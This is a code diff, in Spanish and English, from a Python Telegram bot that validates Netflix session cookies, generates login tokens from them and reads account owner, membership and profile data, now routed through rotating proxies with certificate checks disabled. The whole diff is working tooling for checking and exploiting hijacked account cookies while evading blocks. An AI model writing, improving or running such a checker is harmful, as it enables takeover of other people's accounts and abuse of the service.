@@ -22,8 +22,37 @@ from telegram.ext import (
     ContextTypes,
     CallbackQueryHandler,
 )
-from requests.adapters import HTTPAdapter
-from urllib3.util.retry import Retry
+
+# --- CONFIGURACIÓN DE PROXIES Y ROTACIÓN ---
+PROXY_LIST = []
+try:
+    with open('proxies.txt', 'r') as f:
+        for line in f:
+            line = line.strip()
+            if line:
+                # Asegurar formato http://ip:port
+                if not line.startswith('http'):
+                    line = f"http://{line}"
+                PROXY_LIST.append(line)
+except FileNotFoundError:
+    pass
+
+PROXY_INDEX = 0
+PROXY_LOCK = False  # Evitar problemas de hilos simples
+
+def get_next_proxy():
+    """Obtiene el siguiente proxy de la lista de forma cíclica."""
+    global PROXY_INDEX
+    if not PROXY_LIST:
+        return None
+    
+    current_proxy_url = PROXY_LIST[PROXY_INDEX]
+    PROXY_INDEX = (PROXY_INDEX + 1) % len(PROXY_LIST)
+    
+    return {
+        'http': current_proxy_url,
+        'https': current_proxy_url
+    }
 
 # --- CONFIGURACIÓN DE BASE DE DATOS ---
 DB_FILE = "cookies_bot.db"
@@ -79,53 +108,6 @@ application = None
 
 # Inicializamos la DB al cargar
 init_db()
-
-# --- GESTOR DE PROXIES ROBUSTO ---
-PROXIES_LIST = []
-try:
-    with open('proxies.txt', 'r') as f:
-        for line in f:
-            line = line.strip()
-            if line:
-                PROXIES_LIST.append(line)
-except FileNotFoundError:
-    logger.warning("No se encontró proxies.txt, se usará conexión directa.")
-
-class ProxyRotator:
-    def __init__(self, proxies_list):
-        self.proxies = proxies_list
-        self.index = 0
-        if not self.proxies:
-            self.proxies = [None] 
-
-    def get_next_proxy(self):
-        """Devuelve el siguiente proxy y rota el índice automáticamente."""
-        proxy_str = self.proxies[self.index]
-        self.index = (self.index + 1) % len(self.proxies)
-        
-        if proxy_str:
-            return {'http': f'http://{proxy_str}', 'https': f'http://{proxy_str}'}
-        return {}
-
-    def create_session(self):
-        """Crea una sesión con reintentos automáticos. Si un proxy falla, 
-        la sesión intentará reintentar, pero como hemos rotado el índice globalmente,
-        el próximo intento usará el siguiente proxy de la lista."""
-        session = requests.Session()
-        
-        retry_strategy = Retry(
-            total=3, 
-            backoff_factor=1,
-            status_forcelist=[429, 500, 502, 503, 504],
-        )
-        
-        adapter = HTTPAdapter(max_retries=retry_strategy)
-        session.mount("http://", adapter)
-        session.mount("https://", adapter)
-        
-        return session
-
-PROXY_MANAGER = ProxyRotator(PROXIES_LIST)
 
 START_TEXT = (
     "╔══════════════════════════════╗\n"
@@ -433,7 +415,7 @@ def _extract_netflix_id_from_cookie_header(cookie_header: str) -> Optional[str]:
     return None
 
 
-def _generate_nftoken(cookie_header: str, timeout_s: int = 30) -> Tuple[bool, str, Optional[str]]:
+def _generate_nftoken(cookie_header: str, timeout_s: int = 20) -> Tuple[bool, str, Optional[str]]:
     netflix_id = _extract_netflix_id_from_cookie_header(cookie_header)
     if not netflix_id:
         return False, "Invalid or expired cookie. NetflixId not found.", None
@@ -441,37 +423,41 @@ def _generate_nftoken(cookie_header: str, timeout_s: int = 30) -> Tuple[bool, st
     headers = dict(NFTOKEN_HEADERS)
     headers["Cookie"] = f"NetflixId={netflix_id}"
 
-    # Usamos la sesión con rotación automática
-    session = PROXY_MANAGER.create_session()
+    # Intentar múltiples veces con rotación de proxies si es necesario
+    max_attempts = len(PROXY_LIST) if PROXY_LIST else 1
+    attempts = 0
     
-    try:
-        current_proxy = PROXY_MANAGER.get_next_proxy()
+    while attempts < max_attempts:
+        proxies = get_next_proxy()
         
-        r = session.get(
-            NFTOKEN_API_URL,
-            params=NFTOKEN_QUERY_PARAMS,
-            headers=headers,
-            timeout=timeout_s,
-            proxies=current_proxy,
-            verify=False
-        )
-        
-        r.raise_for_status()
-        data = r.json()
+        try:
+            r = requests.get(
+                NFTOKEN_API_URL,
+                params=NFTOKEN_QUERY_PARAMS,
+                headers=headers,
+                timeout=timeout_s,
+                verify=False,
+                proxies=proxies,
+            )
+            r.raise_for_status()
+            data = r.json()
 
-        td = ((((data.get("value") or {}).get("account") or {}).get("token") or {}).get("default") or {})
-        nftoken = td.get("token")
+            td = ((((data.get("value") or {}).get("account") or {}).get("token") or {}).get("default") or {})
+            nftoken = td.get("token")
 
-        if not nftoken:
-            return False, "Invalid or expired cookie. Token generation failed.", None
+            if not nftoken:
+                return False, "Invalid or expired cookie. Token generation failed.", None
 
-        return True, "Token API returned a valid nftoken.", nftoken
-        
-    except Exception as e:
-        logger.error(f"Error generating nftoken: {e}")
-        return False, "Connection failed or invalid cookie.", None
-    finally:
-        session.close()
+            return True, "Token API returned a valid nftoken.", nftoken
+            
+        except Exception as e:
+            attempts += 1
+            if attempts >= max_attempts:
+                logger.error(f"All proxies failed for nftoken: {e}")
+                return False, "All proxies failed.", None
+            # Si falla, se rota automáticamente en la siguiente iteración del bucle
+            
+    return False, "Max attempts reached.", None
 
 
 def _scrub_text(text: str) -> str:
@@ -532,21 +518,11 @@ def _check_netflix_cookie(cookie_header: str, timeout_s: int = 25) -> Dict[str, 
     txt = ""
     resp = None
 
-    # Try multiple URLs to find the one that loads account data
+    # Rotar proxies entre URLs si es necesario
     for url in urls:
+        proxies = get_next_proxy()
         try:
-            # Usamos el gestor de proxies para obtener un proxy fresco
-            current_proxy = PROXY_MANAGER.get_next_proxy()
-            
-            r = session.get(
-                url, 
-                headers=headers, 
-                timeout=timeout_s, 
-                allow_redirects=True, 
-                verify=False,
-                proxies=current_proxy
-            )
-            
+            r = session.get(url, headers=headers, timeout=timeout_s, allow_redirects=True, verify=False, proxies=proxies)
             if r.status_code == 200 and r.text:
                 # Check if we actually got account data, not just a generic page
                 if "accountOwnerName" in r.text or "firstName" in r.text or "membershipStatus" in r.text:
@@ -623,9 +599,10 @@ def _check_netflix_cookie(cookie_header: str, timeout_s: int = 25) -> Dict[str, 
 
     profiles: list = []
     try:
-        # También rotamos proxy para esta petición
-        profile_proxy = PROXY_MANAGER.get_next_proxy()
-        rp = session.get("https://www.netflix.com/ManageProfiles", timeout=15, verify=False, proxies=profile_proxy)
+        # Usar un nuevo session para verificar perfiles también con rotación
+        sess_check = requests.Session()
+        sess_check.cookies.update(cookie_dict)
+        rp = sess_check.get("https://www.netflix.com/ManageProfiles", timeout=15, verify=False, proxies=get_next_proxy())
         
         if rp.status_code == 200:
             # Try to find profiles in the initial script data too
